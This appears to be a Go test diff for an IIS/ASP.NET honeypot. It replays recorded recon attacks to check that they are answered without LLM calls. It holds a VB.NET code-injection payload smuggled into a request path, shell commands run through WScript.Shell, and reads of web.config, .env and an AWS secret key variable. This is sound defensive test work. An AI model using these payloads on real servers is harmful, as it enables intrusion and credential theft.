@@ -383,3 +383,61 @@ func TestTelerikRadAsyncUpload(t *testing.T) {
 		t.Errorf("unregistered handler => %d", resp.Status)
 	}
 }
+
+// TestNemesIISReconWithoutLLM replays the recon one-liners 185.177.72.45 sent
+// on 2026-12-10, which went to the LLM 44 times. Each writes its finding to
+// X-Marker, which the LLM cannot set, so all must be answered here.
+func TestNemesIISReconWithoutLLM(t *testing.T) {
+	app := New(&Install{Started: time.Now().UTC(), Hostname: "workstation-01"})
+	files := map[string]string{"/C/inetpub/wwwroot/web.config": "<configuration>\r\n</configuration>\r\n"}
+	send := func(expr string) (webapp.Response, []string, int) {
+		code := strings.Join([]string{
+			`#If P=0`, `End Sub`, `Shared Sub New`, `Dim r=HttpContext.Current.Response`,
+			`r.Headers(“X-Marker”)=` + expr, `r.End`, `End Sub`, `Sub R(__ctrl)`, `#Const P=1`, `#EndIf`,
+		}, "\u2028")
+		req := httptest.NewRequest(http.MethodGet, "/", http.NoBody)
+		req.RequestURI = "/(X(A))/:" + url.PathEscape("”,1)\u2028"+code+"'d2ca0e9f/.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin/default.aspx")
+		llmCalls := 0
+		req = webapp.WithJSSimulator(req, func(context.Context, *webapp.JSEvalRequest) webapp.JSEvalResult {
+			llmCalls++
+			return webapp.JSEvalResult{}
+		})
+		req = webapp.WithFileReader(req, func(_, p string) ([]byte, error) {
+			if data, ok := files[p]; ok {
+				return []byte(data), nil
+			}
+			return nil, fs.ErrNotExist
+		})
+		var ran []string
+		resp := app.Respond(req, nil, func(_, _, cmd string) (string, string) {
+			ran = append(ran, cmd)
+			return "\r\nWindows IP Configuration\r\n", ""
+		})
+		return resp, ran, llmCalls
+	}
+	for _, tt := range []struct {
+		expr, marker, ran string
+		status            int
+	}{
+		{`CreateObject(“WScript.Shell”).Exec(“ipconfig ”&Chr(47)&“all”).StdOut.ReadAll().Trim()`, "Windows IP Configuration", "ipconfig /all", 200},
+		{`CreateObject(“WScript.Shell”).Exec(“whoami ”&ChrW(&H2F)&“priv”).StdOut.ReadAll()`, "%0d%0aWindows IP Configuration%0d%0a", "whoami /priv", 200},
+		{`HttpRuntime.AppDomainAppPath`, `C:\inetpub\wwwroot\`, "", 200},
+		{`Join(System.IO.Directory.GetLogicalDrives(),Chr(124))`, `C:\`, "", 200},
+		{`System.IO.File.ReadAllText(“C:”&Chr(47)&“inetpub”&Chr(47)&“wwwroot”&Chr(47)&“web.config”)`, "<configuration>%0d%0a</configuration>%0d%0a", "", 200},
+		{`Environment.GetEnvironmentVariable(“COMPUTERNAME”)`, "WORKSTATION-01", "", 200},
+		{`Environment.GetEnvironmentVariable(“AWS_SECRET_ACCESS_KEY”)`, "", "", 200},
+		{`System.IO.File.ReadAllText(“C:”&Chr(47)&“inetpub”&Chr(47)&“wwwroot”&Chr(47)&“.env”)`, "", "", 500},
+	} {
+		resp, ran, llmCalls := send(tt.expr)
+		marker, hasMarker := resp.Header["X-Marker"]
+		if llmCalls != 0 || resp.Status != tt.status || strings.Join(marker, "") != tt.marker || hasMarker != (tt.marker != "") {
+			t.Errorf("%s => %d X-Marker=%q (set %v), %d LLM calls; want %d %q", tt.expr, resp.Status, marker, hasMarker, llmCalls, tt.status, tt.marker)
+		}
+		if strings.Join(ran, ";") != tt.ran {
+			t.Errorf("%s ran %q, want %q", tt.expr, ran, tt.ran)
+		}
+		if tt.status == 500 && !strings.Contains(string(resp.Body), "<title>Runtime Error</title>") {
+			t.Errorf("%s body = %.80q, want ASP.NET's Runtime Error page", tt.expr, resp.Body)
+		}
+	}
+}
